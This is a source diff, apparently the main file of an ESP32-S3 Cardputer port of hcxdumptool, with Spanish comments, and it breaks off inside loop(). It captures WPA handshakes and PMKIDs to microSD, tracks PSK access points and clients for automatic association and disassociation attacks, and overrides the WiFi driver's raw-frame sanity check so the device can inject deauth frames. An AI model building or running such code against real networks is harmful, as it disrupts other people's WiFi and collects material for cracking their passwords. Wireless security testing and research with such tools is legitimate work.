@@ -1,0 +1,903 @@
+/*===========================================================================*/
+/* hcxdumptool — port a M5Stack Cardputer / Cardputer ADV (ESP32-S3)         */
+/* Milestone 1: captura pasiva 2.4 GHz (beacons/probes) -> PCAPNG en microSD  */
+/*===========================================================================*/
+#include <Arduino.h>
+#include <string.h>
+#include <FS.h>
+#include <SD.h>
+#include <SPI.h>
+#include <M5Cardputer.h>
+#include <WiFi.h>
+#include <esp_wifi.h>
+#include <esp_timer.h>
+#include <freertos/FreeRTOS.h>
+#include <freertos/queue.h>
+
+#include "pcapng_writer.h"
+#include "eapol.h"
+#include "attack.h"
+
+/*---------------------------------------------------------------------------*/
+/* Parche n0xa/ESP32Marauder: sobrescribe el sanity check del driver WiFi     */
+/* para permitir TX de tramas 802.11 "no estándar" (deauth, assoc, ...).      */
+/* Requiere el flag de linker -Wl,-z,muldefs (ver platformio.ini).            */
+extern "C" int ieee80211_raw_frame_sanity_check(int32_t arg, int32_t arg2, int32_t arg3)
+{
+    static int logcount = 0;
+    if (logcount < 8) {
+        Serial.printf("[sanity] arg=%d (0x%04x) arg2=%d arg3=%d\n",
+                      (int)arg, (unsigned)(arg & 0xffff), (int)arg2, (int)arg3);
+        logcount++;
+    }
+    /* n0xa magic 31337 (0x7A69) */
+    if (arg == 31337) return 1;
+    return 0;
+}
+
+/*---------------------------------------------------------------------------*/
+/* SD card (SPI / FSPI) — Cardputer family pinout (Cardputer y Cardputer ADV */
+/* comparten estos pines; la pantalla va en SPI3 y no interfiere).           */
+#define SD_SCK   40
+#define SD_MISO  39
+#define SD_MOSI  14
+#define SD_CS    12
+
+#define SNAPLEN          1024   /* pcapng snap length (bytes) */
+#define RX_QUEUE_LEN     24
+#define CHANNEL_DWELL_MS 250    /* tiempo por canal */
+#define CHANNEL_MIN      1
+#define CHANNEL_MAX      13     /* 2.4 GHz, incluye 12/13 (UE) */
+#define FLUSH_EVERY      64     /* flush a SD cada N paquetes */
+
+#define SEEN_MAX         128    /* dedup de BSSIDs vistos (log de "nuevo AP") */
+
+/* Panel ST7789V2 nativo 135x240 + offset_rotation=1 => setRotation(0) = landscape 240x135 */
+#define DISPLAY_ROTATION 0
+
+/* Directorio en la microSD donde se guardan las capturas */
+#define CAPTURE_DIR "/hcxdumptool-esp32"
+
+/*---------------------------------------------------------------------------*/
+struct rx_pkt_t {
+    uint64_t ts_us;     /* esp_timer_get_time() en microsegundos */
+    uint16_t freq_mhz;
+    int8_t   rssi;
+    uint16_t len;
+    uint8_t  data[SNAPLEN];
+};
+
+static QueueHandle_t s_rxQueue = nullptr;
+static fs::File s_outFile;
+
+static uint32_t s_rxCount     = 0;
+static uint32_t s_beaconCount = 0;
+static uint32_t s_probeCount  = 0;
+static uint32_t s_eapolCount  = 0;
+static uint32_t s_dropped     = 0;
+static uint32_t s_writeErr    = 0;
+static uint32_t s_txOk        = 0;
+static uint32_t s_txFail      = 0;
+static uint8_t  s_lastApMac[6] = {0};
+static uint8_t  s_lastApChannel = 1;
+
+/* AP tracking + ataque automático (estilo hcxdumptool) */
+#define AP_MAX 64
+struct ap_entry_t {
+    uint8_t  mac[6];
+    uint8_t  channel;
+    bool     is_psk;
+    uint8_t  essid[33];
+    uint8_t  essid_len;
+    uint32_t last_attack;
+};
+static ap_entry_t s_aps[AP_MAX];
+static int     s_apCount = 0;
+static uint8_t s_attackClientMac[6] = {0};
+
+/* hold de canal: al ver EAPOL, quedarnos en el canal para capturar M2/M3/M4 */
+static volatile bool     s_holdChannel = false;
+static volatile uint32_t s_holdUntil = 0;
+
+/* pantalla: se apaga a los 30s sin actividad, se enciende con cualquier tecla */
+static bool     s_screenOn = true;
+static uint32_t s_lastActivity = 0;
+static volatile uint8_t  s_channel   = CHANNEL_MIN;
+static String s_filename;
+
+/* dedup de BSSID para no spamear "nuevo AP" por cada beacon */
+static uint8_t  s_seenBssid[SEEN_MAX][6];
+static uint16_t s_seenCount = 0;
+
+/* dedup de MACs de clientes (contador de CLIENTs) */
+#define CLIENT_MAX 256
+static uint8_t  s_seenClient[CLIENT_MAX][6];
+static uint16_t s_clientCount = 0;
+
+/* dedup del log EAPOL: no spamear reintentos del mismo par AP+cliente+handshake */
+#define EAPOL_LOG_MAX 64
+struct eapol_log_key_t {
+    uint8_t ap[6];
+    uint8_t client[6];
+    uint8_t hs;
+};
+static eapol_log_key_t s_eapolLog[EAPOL_LOG_MAX];
+static int s_eapolLogCount = 0;
+
+static bool eapolAlreadyLogged(const uint8_t *ap, const uint8_t *client, uint8_t hs)
+{
+    for (int i = 0; i < s_eapolLogCount; i++) {
+        if (s_eapolLog[i].hs == hs &&
+            memcmp(s_eapolLog[i].ap, ap, 6) == 0 &&
+            memcmp(s_eapolLog[i].client, client, 6) == 0) return true;
+    }
+    if (s_eapolLogCount < EAPOL_LOG_MAX) {
+        memcpy(s_eapolLog[s_eapolLogCount].ap, ap, 6);
+        memcpy(s_eapolLog[s_eapolLogCount].client, client, 6);
+        s_eapolLog[s_eapolLogCount].hs = hs;
+        s_eapolLogCount++;
+    }
+    return false;
+}
+
+/* ataques dirigidos: al AP (assoc/PMKID) y a los clientes (disassoc) */
+static uint32_t s_apAtkCount  = 0;
+static uint32_t s_cliAtkCount = 0;
+
+/*---------------------------------------------------------------------------*/
+static uint16_t channelToFreq(uint8_t ch)
+{
+    if (ch == 14) return 2484;
+    if (ch >= 1 && ch <= 13) return (uint16_t)(2412 + (ch - 1) * 5);
+    return 2412;
+}
+
+static const char *subtypeName(uint8_t fc0)
+{
+    uint8_t type = (fc0 >> 2) & 0x03;
+    uint8_t sub  = (fc0 >> 4) & 0x0F;
+    if (type != 0) return "DATA/CTL";
+    switch (sub) {
+        case 0x0: return "ASSOC_REQ";
+        case 0x1: return "ASSOC_RESP";
+        case 0x4: return "PROBE_REQ";
+        case 0x5: return "PROBE_RESP";
+        case 0x8: return "BEACON";
+        case 0xa: return "DISASSOC";
+        case 0xb: return "AUTH";
+        case 0xc: return "DEAUTH";
+        default:  return "MGMT?";
+    }
+}
+
+static void macToStr(const uint8_t *m, char *out)
+{
+    sprintf(out, "%02x:%02x:%02x:%02x:%02x:%02x",
+            m[0], m[1], m[2], m[3], m[4], m[5]);
+}
+
+/* devuelve el offset donde empiezan los IEs en una trama de gestión */
+static uint16_t ieOffset(uint8_t subtype)
+{
+    /* beacon / probe response: cabecera MAC(24) + ts(8) + interval(2) + cap(2) */
+    if (subtype == 0x8 || subtype == 0x5) return 24 + 12;
+    /* probe request / assoc req / auth: cabecera MAC(24) + cuerpo variable */
+    return 24;
+}
+
+/* extrae el SSID (IE id=0) de una trama de gestión; devuelve longitud o -1 */
+static int extractSsid(const uint8_t *frame, uint16_t len, uint8_t subtype,
+                       char *out, size_t outmax)
+{
+    if (outmax == 0) return -1;
+    out[0] = '\0';
+    uint16_t off = ieOffset(subtype);
+    while (off + 2 <= len) {
+        uint8_t id  = frame[off];
+        uint8_t ln  = frame[off + 1];
+        off += 2;
+        if (off + ln > len) break;
+        if (id == 0x00) { /* SSID */
+            size_t n = ln < (outmax - 1) ? ln : (outmax - 1);
+            memcpy(out, frame + off, n);
+            out[n] = '\0';
+            return ln;
+        }
+        off += ln;
+    }
+    return -1;
+}
+
+static bool bssidSeen(const uint8_t *bssid)
+{
+    for (uint16_t i = 0; i < s_seenCount; i++) {
+        if (memcmp(s_seenBssid[i], bssid, 6) == 0) return true;
+    }
+    return false;
+}
+
+static void rememberBssid(const uint8_t *bssid)
+{
+    if (s_seenCount < SEEN_MAX) {
+        memcpy(s_seenBssid[s_seenCount], bssid, 6);
+        s_seenCount++;
+    }
+}
+
+/*---------------------------------------------------------------------------*/
+/* Promiscuous RX: called from the WiFi task. NO hacer Serial aquí.           */
+static void rxCallback(void *buf, wifi_promiscuous_pkt_type_t type)
+{
+    wifi_promiscuous_pkt_t *ppkt = (wifi_promiscuous_pkt_t *)buf;
+    if (ppkt == nullptr) return;
+
+    if (type != WIFI_PKT_MGMT && type != WIFI_PKT_DATA) return;
+
+    uint16_t len = (uint16_t)ppkt->rx_ctrl.sig_len;
+    if (len < 2 || len > SNAPLEN) return;
+
+    const uint8_t *frame = ppkt->payload;
+    uint8_t fc0 = frame[0];
+    uint8_t subtype = (fc0 >> 4) & 0x0F;
+
+    bool want = false;
+    if (type == WIFI_PKT_MGMT) {
+        if (subtype == 0x8) {
+            want = true;
+            s_beaconCount++;
+            /* addr2 = BSSID; recordar como objetivo de deauth */
+            memcpy(s_lastApMac, frame + 10, 6);
+            s_lastApChannel = s_channel;
+        } else if (subtype == 0x4 || subtype == 0x5) {
+            want = true;
+            s_probeCount++;
+        } else if (subtype == 0x0 || subtype == 0x2) {
+            /* assoc req / reassoc req: PMKID del cliente (AP-less desde cliente) */
+            want = true;
+        }
+    } else if (type == WIFI_PKT_DATA) {
+        /* capturar tramas EAPOL (4-way handshake / PMKID) */
+        if (hcxpcap::isEapolFrame(frame, len)) {
+            want = true;
+            s_eapolCount++;
+        }
+    }
+    if (!want) return;
+
+    rx_pkt_t pkt;
+    pkt.ts_us    = (uint64_t)esp_timer_get_time();
+    pkt.freq_mhz = channelToFreq(s_channel);
+    pkt.rssi     = (int8_t)ppkt->rx_ctrl.rssi;
+    pkt.len      = len;
+    memcpy(pkt.data, frame, len);
+
+    if (xQueueSend(s_rxQueue, &pkt, 0) != pdTRUE) {
+        s_dropped++;
+    }
+}
+
+/*---------------------------------------------------------------------------*/
+static bool fileWrite(const uint8_t *data, size_t len, void *ctx)
+{
+    fs::File *f = (fs::File *)ctx;
+    return f->write(data, len) == len;
+}
+
+/* Log detallado (throttled) de una trama capturada */
+static void logPacketDetail(const rx_pkt_t &pkt)
+{
+    uint8_t fc0 = pkt.data[0];
+    uint8_t subtype = (fc0 >> 4) & 0x0F;
+    char a2[18] = {0};
+    char a3[18] = {0};
+    if (pkt.len >= 16) macToStr(pkt.data + 10, a2);
+    if (pkt.len >= 22) macToStr(pkt.data + 16, a3);
+
+    char ssid[33] = {0};
+    int slen = extractSsid(pkt.data, pkt.len, subtype, ssid, sizeof(ssid));
+
+    Serial.printf("  [%s] ch=%d rssi=%d len=%u ta=%s",
+                  subtypeName(fc0), s_channel, pkt.rssi, pkt.len, a2);
+    if (slen >= 0) {
+        /* escapar no imprimibles */
+        Serial.printf(" ssid=");
+        for (int i = 0; ssid[i]; i++) {
+            unsigned char c = (unsigned char)ssid[i];
+            if (c >= 0x20 && c < 0x7f) Serial.write(c);
+            else Serial.printf("\\x%02x", c);
+        }
+    }
+    Serial.println();
+}
+
+/* Log "nuevo AP" la primera vez que se ve un BSSID en un beacon */
+static void logNewAp(const rx_pkt_t &pkt)
+{
+    uint8_t fc0 = pkt.data[0];
+    uint8_t subtype = (fc0 >> 4) & 0x0F;
+    if (subtype != 0x8) return;
+    if (pkt.len < 22) return;
+
+    const uint8_t *bssid = pkt.data + 16;
+    if (bssidSeen(bssid)) return;
+    rememberBssid(bssid);
+
+    char b[18] = {0};
+    macToStr(bssid, b);
+    char ssid[33] = {0};
+    int slen = extractSsid(pkt.data, pkt.len, subtype, ssid, sizeof(ssid));
+
+    Serial.printf("  NEW AP: bssid=%s ch=%d rssi=%d", b, s_channel, pkt.rssi);
+    if (slen >= 0) {
+        Serial.printf(" ssid=");
+        for (int i = 0; ssid[i]; i++) {
+            unsigned char c = (unsigned char)ssid[i];
+            if (c >= 0x20 && c < 0x7f) Serial.write(c);
+            else Serial.printf("\\x%02x", c);
+        }
+    }
+    Serial.println();
+}
+
+/* Log EAPOL (M1-M4, PMKID) — solo si la trama es EAPOL */
+static void logEapol(const rx_pkt_t &pkt)
+{
+    hcxpcap::eapol_info_t info;
+    if (!hcxpcap::parseEapol(pkt.data, pkt.len, info)) return;
+
+    /* mantener el canal (máx 25s, no extensible) para capturar el handshake */
+    if (!s_holdChannel) {
+        s_holdChannel = true;
+        s_holdUntil = millis() + 25000;
+    }
+
+    /* dedup: no spamear reintentos del mismo par AP+cliente+handshake */
+    if (eapolAlreadyLogged(info.mac_ap, info.mac_client, (uint8_t)info.handshake)) return;
+
+    char ap[18] = {0};
+    char cli[18] = {0};
+    macToStr(info.mac_ap, ap);
+    macToStr(info.mac_client, cli);
+    Serial.printf("  EAPOL M%d ap=%s cli=%s rc=%llu", info.handshake, ap, cli,
+                  (unsigned long long)info.replay_count);
+    if (info.has_pmkid) {
+        Serial.printf(" PMKID=");
+        for (int i = 0; i < 16; i++) Serial.printf("%02x", info.pmkid[i]);
+    }
+    Serial.println();
+}
+
+/*---------------------------------------------------------------------------*/
+/* Inyección: TX de tramas 802.11 crudas via esp_wifi_80211_tx (API interna). */
+static void txDoneCb(const esp_80211_tx_info_t *info)
+{
+    if (info == nullptr) return;
+    if (info->tx_status == WIFI_SEND_SUCCESS) s_txOk++;
+    else s_txFail++;
+}
+
+/*---------------------------------------------------------------------------*/
+/* AP tracking + detección de PSK (para el ataque automático)                 */
+static uint8_t freqToChannel(uint16_t freq)
+{
+    if (freq >= 2412 && freq <= 2472) return (uint8_t)((freq - 2412) / 5 + 1);
+    if (freq == 2484) return 14;
+    return 0;
+}
+
+static bool akmIsPsk(const uint8_t *suite)
+{
+    if (suite[0] == 0x00 && suite[1] == 0x0f && suite[2] == 0xac)
+        return (suite[3] == 2 || suite[3] == 4 || suite[3] == 6);  /* PSK/FT-PSK/PSK-256 */
+    if (suite[0] == 0x00 && suite[1] == 0x50 && suite[2] == 0xf2)
+        return (suite[3] == 2);  /* WPA PSK */
+    return false;
+}
+
+static bool beaconIsPsk(const uint8_t *frame, uint16_t len)
+{
+    uint16_t off = 24 + 12;  /* beacon: MAC(24) + ts(8) + interval(2) + cap(2) */
+    while (off + 2 <= len) {
+        uint8_t id = frame[off];
+        uint8_t ln = frame[off + 1];
+        off += 2;
+        if (off + ln > len) break;
+        if (id == 0x30 && ln >= 12) {
+            /* RSN IE: version(2) + group(4) + pcount(2) + pairwise + acount(2) + akm */
+            const uint8_t *p = frame + off + 6;
+            uint16_t pcount = p[0] | (p[1] << 8);
+            p += 2 + pcount * 4;
+            if (p + 2 > frame + off + ln) { off += ln; continue; }
+            uint16_t acount = p[0] | (p[1] << 8);
+            p += 2;
+            for (int a = 0; a < acount; a++) {
+                if (p + 4 > frame + off + ln) break;
+                if (akmIsPsk(p)) return true;
+                p += 4;
+            }
+        } else if (id == 0xdd && ln >= 4 &&
+                   frame[off] == 0x00 && frame[off+1] == 0x50 &&
+                   frame[off+2] == 0xf2 && frame[off+3] == 0x01) {
+            return true;  /* WPA (PSK, simplificado) */
+        }
+        off += ln;
+    }
+    return false;
+}
+
+/* extrae el PMKID de un association/reassociation request (PMKID del cliente) */
+static bool extractPmkidFromAssoc(const uint8_t *frame, uint16_t len, uint8_t pmkid[16])
+{
+    uint8_t subtype = (frame[0] >> 4) & 0x0F;
+    /* assoc req: MAC(24)+cap(2)+listen(2); reassoc req: +current_ap(6) */
+    uint16_t off = (subtype == 0x2) ? 24 + 2 + 2 + 6 : 24 + 2 + 2;
+    while (off + 2 <= len) {
+        uint8_t id = frame[off];
+        uint8_t ln = frame[off + 1];
+        off += 2;
+        if (off + ln > len) break;
+        if (id == 0x30 && ln >= 20) {
+            const uint8_t *p = frame + off;
+            p += 6;  /* version(2) + group(4) */
+            uint16_t pcount = p[0] | (p[1] << 8);
+            p += 2 + pcount * 4;
+            if (p + 2 > frame + off + ln) break;
+            uint16_t acount = p[0] | (p[1] << 8);
+            p += 2 + acount * 4;
+            p += 2;  /* capabilities(2) */
+            if (p + 2 > frame + off + ln) break;
+            uint16_t pmkid_count = p[0] | (p[1] << 8);
+            p += 2;
+            if (pmkid_count >= 1 && p + 16 <= frame + off + ln) {
+                memcpy(pmkid, p, 16);
+                return true;
+            }
+        }
+        off += ln;
+    }
+    return false;
+}
+
+/* loguear el PMKID del cliente (association/reassociation request) */
+static void logClientPmkid(const rx_pkt_t &pkt)
+{
+    uint8_t subtype = (pkt.data[0] >> 4) & 0x0F;
+    if (subtype != 0x0 && subtype != 0x2) return;
+    uint8_t pmkid[16];
+    if (!extractPmkidFromAssoc(pkt.data, pkt.len, pmkid)) return;
+
+    char ap[18] = {0};
+    char cli[18] = {0};
+    macToStr(pkt.data + 4, ap);    /* addr1 = AP lejano */
+    macToStr(pkt.data + 10, cli);  /* addr2 = cliente */
+    Serial.printf("  PMKID-CLIENT ap=%s cli=%s pmkid=", ap, cli);
+    for (int i = 0; i < 16; i++) Serial.printf("%02x", pmkid[i]);
+    Serial.println();
+}
+
+static ap_entry_t *findAp(const uint8_t *mac)
+{
+    for (int i = 0; i < s_apCount; i++) {
+        if (memcmp(s_aps[i].mac, mac, 6) == 0) return &s_aps[i];
+    }
+    if (s_apCount < AP_MAX) {
+        ap_entry_t *ap = &s_aps[s_apCount++];
+        memset(ap, 0, sizeof(*ap));
+        memcpy(ap->mac, mac, 6);
+        return ap;
+    }
+    return nullptr;
+}
+
+static void processBeaconForAttack(const rx_pkt_t &pkt)
+{
+    uint8_t subtype = (pkt.data[0] >> 4) & 0x0F;
+    if (subtype != 0x8) return;
+    if (pkt.len < 22) return;
+
+    ap_entry_t *ap = findAp(pkt.data + 10);  /* addr2 = BSSID */
+    if (ap == nullptr) return;
+
+    ap->channel = freqToChannel(pkt.freq_mhz);
+    ap->is_psk  = beaconIsPsk(pkt.data, pkt.len);
+    char ssid[33] = {0};
+    int slen = extractSsid(pkt.data, pkt.len, subtype, ssid, sizeof(ssid));
+    if (slen > 0 && slen < (int)sizeof(ap->essid)) {
+        memcpy(ap->essid, ssid, slen);
+        ap->essid_len = (uint8_t)slen;
+    }
+}
+
+static void rememberClient(const uint8_t *mac)
+{
+    for (uint16_t i = 0; i < s_clientCount; i++) {
+        if (memcmp(s_seenClient[i], mac, 6) == 0) return;
+    }
+    if (s_clientCount < CLIENT_MAX) {
+        memcpy(s_seenClient[s_clientCount], mac, 6);
+        s_clientCount++;
+    }
+}
+
+static void trackClient(const rx_pkt_t &pkt)
+{
+    uint8_t type = (pkt.data[0] >> 2) & 0x03;
+    uint8_t subtype = (pkt.data[0] >> 4) & 0x0F;
+    if (type == 0 && pkt.len >= 16) {
+        /* probe req / assoc req / reassoc req: addr2 = cliente */
+        if (subtype == 0x4 || subtype == 0x0 || subtype == 0x2) {
+            rememberClient(pkt.data + 10);
+        }
+    } else if (type == 2) {
+        hcxpcap::eapol_info_t info;
+        if (hcxpcap::parseEapol(pkt.data, pkt.len, info)) {
+            rememberClient(info.mac_client);
+        }
+    }
+}
+
+/* Writer task: drain RX queue -> EPB -> SD. Aquí sí se puede loguear. */
+static void writerTask(void *arg)
+{
+    rx_pkt_t pkt;
+    uint32_t sinceFlush = 0;
+    uint32_t pktLogged  = 0;
+
+    for (;;) {
+        if (xQueueReceive(s_rxQueue, &pkt, portMAX_DELAY) != pdTRUE) continue;
+
+        uint64_t tsNs = pkt.ts_us * 1000ULL;
+        bool ok = hcxpcap::writePacket(fileWrite, &s_outFile, tsNs,
+                                       pkt.freq_mhz, pkt.rssi,
+                                       pkt.data, pkt.len);
+        if (ok) {
+            s_rxCount++;
+        } else {
+            s_writeErr++;
+            s_dropped++;
+        }
+
+        /* loguear detalle: primeros 40 paquetes + luego 1 de cada 100 */
+        if (pktLogged < 40 || (pktLogged % 100) == 0) {
+            logPacketDetail(pkt);
+        }
+        pktLogged++;
+
+        /* loguear APs nuevos (beacons) */
+        logNewAp(pkt);
+
+        /* loguear PMKID del cliente (association/reassociation request) */
+        logClientPmkid(pkt);
+
+        /* trackear AP para el ataque automático */
+        processBeaconForAttack(pkt);
+
+        /* trackear clientes */
+        trackClient(pkt);
+
+        /* loguear EAPOL (handshake / PMKID) */
+        if (hcxpcap::isEapolFrame(pkt.data, pkt.len)) logEapol(pkt);
+
+        if (++sinceFlush >= FLUSH_EVERY) {
+            s_outFile.flush();
+            sinceFlush = 0;
+        }
+    }
+}
+
+/*---------------------------------------------------------------------------*/
+static String makeFilename()
+{
+    for (int i = 0; i < 100; i++) {
+        String name = (i == 0) ? CAPTURE_DIR "/hcxdump.pcapng"
+                               : CAPTURE_DIR "/hcxdump" + String(i) + ".pcapng";
+        if (!SD.exists(name)) return name;
+    }
+    return CAPTURE_DIR "/hcxdump.pcapng";
+}
+
+static void logInit()
+{
+    Serial.println("=== hcxdumptool-esp32 v0.1 ===");
+    Serial.printf("chip: %s rev=%u cores=%u\n",
+                  ESP.getChipModel(), (unsigned)ESP.getChipRevision(),
+                  (unsigned)ESP.getChipCores());
+    Serial.printf("flash: %u MB, speed=%u MHz\n",
+                  (unsigned)(ESP.getFlashChipSize() / (1024 * 1024)),
+                  (unsigned)ESP.getFlashChipSpeed() / 1000000u);
+    Serial.printf("psram: %u bytes (free %u)\n",
+                  (unsigned)ESP.getPsramSize(), (unsigned)ESP.getFreePsram());
+    Serial.printf("heap free: %u bytes\n", (unsigned)ESP.getFreeHeap());
+    Serial.printf("idf: %s\n", ESP.getSdkVersion());
+
+    uint8_t mac[6] = {0};
+    esp_err_t e = esp_wifi_get_mac(WIFI_IF_STA, mac);
+    char m[18] = {0};
+    macToStr(mac, m);
+    Serial.printf("wifi MAC: %s (%s)\n", m, esp_err_to_name(e));
+}
+
+static void drawSplash()
+{
+    auto &d = M5Cardputer.Display;
+    d.startWrite();
+    d.fillScreen(TFT_BLACK);
+
+    const char *title = "HCXDUMPTOOL";
+    const char *z     = "ZerBea's";
+    const char *by    = "for ESP32 by Teno";
+    const char *wait  = "Please wait...";
+    const char *ver   = "v0.1";
+
+    /* tamaño del título: lo más grande que cabe */
+    int tsz = 0;
+    for (int t = 1; t <= 12; t++) {
+        d.setTextSize(t);
+        if (d.textWidth(title) > d.width() - 8) break;
+        tsz = t;
+    }
+    d.setTextSize(tsz > 0 ? tsz : 1);
+    int titleH = d.fontHeight();
+    int titleW = d.textWidth(title);
+    int titleX = (d.width() - titleW) / 2;   /* izquierda de la H */
+
+    d.setTextSize(2);
+    int zH = d.fontHeight();
+    int byH = d.fontHeight();
+
+    d.setTextSize(1);
+    int waitH = d.fontHeight();
+
+    int gapZ = 4, gapBy = 6, gapW = 8, gapV = 6;
+    int totalH = zH + gapZ + titleH + gapBy + byH + gapW + waitH + gapV + waitH;
+    int y = (d.height() - totalH) / 2;
+    if (y < 0) y = 0;
+
+    /* ZerBea's: cyan, alineado al inicio de la H */
+    d.setTextSize(2);
+    d.setTextColor(TFT_CYAN, TFT_BLACK);
+    d.setCursor(titleX, y);
+    d.print(z);
+
+    /* HCXDUMPTOOL: verde */
+    d.setTextSize(tsz > 0 ? tsz : 1);
+    d.setTextColor(TFT_GREEN, TFT_BLACK);
+    d.setCursor(titleX, y + zH + gapZ);
+    d.print(title);
+
+    /* for ESP32 by Teno: naranja, centrado */
+    d.setTextSize(2);
+    d.setTextColor(TFT_ORANGE, TFT_BLACK);
+    int byY = y + zH + gapZ + titleH + gapBy;
+    d.setCursor((d.width() - d.textWidth(by)) / 2, byY);
+    d.print(by);
+
+    /* Please wait...: blanco, centrado */
+    d.setTextSize(1);
+    d.setTextColor(TFT_WHITE, TFT_BLACK);
+    int waitY = byY + byH + gapW;
+    d.setCursor((d.width() - d.textWidth(wait)) / 2, waitY);
+    d.print(wait);
+
+    /* versión: gris tenue */
+    d.setTextColor(TFT_DARKGREY, TFT_BLACK);
+    d.setCursor((d.width() - d.textWidth(ver)) / 2, waitY + waitH + gapV);
+    d.print(ver);
+
+    d.endWrite();
+}
+
+static void drawStatus()
+{
+    auto &d = M5Cardputer.Display;
+    d.startWrite();
+    d.fillScreen(TFT_BLACK);
+    d.setTextSize((float)d.width() / 160.0f);
+    int lh = d.fontHeight() + 4;
+    int y = 4;
+
+    d.setTextColor(TFT_CYAN, TFT_BLACK);
+    d.setCursor(2, y); y += lh;
+    d.printf("CH %-2d   PKT %u   DROP %u", s_channel, (unsigned int)s_rxCount, (unsigned int)s_dropped);
+
+    d.setTextColor(TFT_GREEN, TFT_BLACK);
+    d.setCursor(2, y); y += lh;
+    d.printf("BCN %u  PRB %u", (unsigned int)s_beaconCount, (unsigned int)s_probeCount);
+
+    d.setTextColor(TFT_ORANGE, TFT_BLACK);
+    d.setCursor(2, y); y += lh;
+    d.printf("APs %d   TX %u/%u", s_apCount, (unsigned int)s_txOk, (unsigned int)s_txFail);
+
+    d.setTextColor(TFT_MAGENTA, TFT_BLACK);
+    d.setCursor(2, y); y += lh;
+    d.printf("CLIENTs %u", (unsigned int)s_clientCount);
+
+    d.setTextColor(TFT_WHITE, TFT_BLACK);
+    d.setCursor(2, y); y += lh;
+    d.printf("ASSOC %u  DISS %u", (unsigned int)s_apAtkCount, (unsigned int)s_cliAtkCount);
+
+    /* heap: abajo de todo, separado del resto de estadísticas */
+    d.setTextSize((float)d.width() / 160.0f);
+    d.setTextColor(TFT_DARKGREY, TFT_BLACK);
+    d.setCursor(2, d.height() - d.fontHeight() - 2);
+    d.printf("heap %uK", (unsigned int)(ESP.getFreeHeap() / 1024));
+    d.endWrite();
+}
+
+/*---------------------------------------------------------------------------*/
+void setup()
+{
+    Serial.begin(115200);
+    delay(500);
+
+    /* init WiFi temprano para poder leer el MAC real (si no, get_mac da zeros) */
+    WiFi.mode(WIFI_STA);
+    WiFi.disconnect();
+    delay(100);
+
+    logInit();
+
+    M5Cardputer.begin();  /* con teclado para el wake de pantalla */
+    M5Cardputer.Display.setRotation(DISPLAY_ROTATION);
+    Serial.printf("display: %dx%d rotation=%d\n",
+                  M5Cardputer.Display.width(), M5Cardputer.Display.height(),
+                  DISPLAY_ROTATION);
+    Serial.println("M5Cardputer.begin() OK");
+
+    /* splash 4s */
+    drawSplash();
+    delay(4000);
+
+    /* --- SD --- */
+    SPI.begin(SD_SCK, SD_MISO, SD_MOSI, SD_CS);
+    bool sdok = SD.begin(SD_CS, SPI, 25000000);
+    Serial.printf("SD.begin(): %s\n", sdok ? "OK" : "FAIL");
+    if (!sdok) {
+        M5Cardputer.Display.setCursor(2, 20);
+        M5Cardputer.Display.print("SD fail");
+        Serial.println("FATAL: SD no montada. Revisar tarjeta/pines.");
+        for (;;) { delay(1000); }
+    }
+
+    uint8_t ct = SD.cardType();
+    Serial.printf("SD type: %s, size=%llu MB\n",
+                  ct == CARD_MMC ? "MMC" : ct == CARD_SD ? "SDSC"
+                  : ct == CARD_SDHC ? "SDHC" : "UNKNOWN",
+                  (unsigned long long)(SD.cardSize() / (1024 * 1024)));
+
+    /* asegurar el directorio de capturas */
+    if (!SD.exists(CAPTURE_DIR)) {
+        bool m = SD.mkdir(CAPTURE_DIR);
+        Serial.printf("mkdir %s: %s\n", CAPTURE_DIR, m ? "OK" : "FAIL");
+    } else {
+        Serial.printf("dir %s: exists\n", CAPTURE_DIR);
+    }
+
+    uint8_t mac[6] = {0};
+    esp_wifi_get_mac(WIFI_IF_STA, mac);
+    s_filename = makeFilename();
+    s_outFile = SD.open(s_filename, FILE_WRITE);
+    Serial.printf("open %s: %s\n", s_filename.c_str(),
+                  s_outFile ? "OK" : "FAIL");
+    if (!s_outFile) {
+        Serial.println("FATAL: no se pudo crear el archivo");
+        for (;;) { delay(1000); }
+    }
+    if (!hcxpcap::writeHeader(fileWrite, &s_outFile, mac, SNAPLEN)) {
+        Serial.println("WARN: error escribiendo cabecera pcapng");
+    }
+    /* custom block (formato hcxdumptool) — metadata en cero en captura pasiva */
+    hcxpcap::custom_block_meta_t meta;
+    hcxpcap::writeCustomBlock(fileWrite, &s_outFile, meta);
+    s_outFile.flush();
+
+    /* --- WiFi sniffer --- */
+    esp_err_t e;
+    e = esp_wifi_set_promiscuous_rx_cb(rxCallback);
+    Serial.printf("set_promiscuous_rx_cb: %s\n", esp_err_to_name(e));
+    e = esp_wifi_set_promiscuous(true);
+    Serial.printf("set_promiscuous(true): %s\n", esp_err_to_name(e));
+    e = esp_wifi_set_channel(CHANNEL_MIN, WIFI_SECOND_CHAN_NONE);
+    Serial.printf("set_channel(1): %s\n", esp_err_to_name(e));
+    e = esp_wifi_register_80211_tx_cb(txDoneCb);
+    Serial.printf("register_tx_cb: %s\n", esp_err_to_name(e));
+
+    /* MAC de ataque (roaming client) — localmente administrada, aleatoria */
+    s_attackClientMac[0] = 0x02;
+    for (int i = 1; i < 6; i++) s_attackClientMac[i] = (uint8_t)esp_random();
+
+    s_rxQueue = xQueueCreate(RX_QUEUE_LEN, sizeof(rx_pkt_t));
+    Serial.printf("rx queue: %s\n", s_rxQueue ? "OK" : "FAIL");
+    if (s_rxQueue == nullptr) {
+        Serial.println("FATAL: sin memoria para la cola");
+        for (;;) { delay(1000); }
+    }
+    xTaskCreatePinnedToCore(writerTask, "writer", 16384, nullptr, 1, nullptr, 0);
+
+    Serial.printf("capture ACTIVE -> %s\n", s_filename.c_str());
+    Serial.println("----------------------------------------");
+}
+
+void loop()
+{
+    static uint32_t lastHop   = 0;
+    static uint32_t lastDraw  = 0;
+    static uint32_t lastStats = 0;
+    static uint32_t lastRxCount = 0;
+    uint32_t now = millis();
+
+    /* pantalla: dormir a los 30s sin actividad, despertar con cualquier tecla */
+    M5Cardputer.update();
+    if (M5Cardputer.Keyboard.isChange()) {
+        if (!s_screenOn) {
+            s_screenOn = true;
+            M5Cardputer.Display.wakeup();
+            lastDraw = 0;  /* forzar redibujado */
+        }
+        s_lastActivity = now;
+    }
+    if (s_screenOn && (now - s_lastActivity >= 30000)) {
+        s_screenOn = false;
+        M5Cardputer.Display.sleep();
+    }
+
+    /* channel hopping (pausado durante el hold de EAPOL) */
+    if (s_holdChannel && now >= s_holdUntil) s_holdChannel = false;
+    if (!s_holdChannel && (now - lastHop >= CHANNEL_DWELL_MS)) {
+        lastHop = now;
+        uint8_t next = (s_channel >= CHANNEL_MAX) ? CHANNEL_MIN : s_channel + 1;
+        s_channel = next;
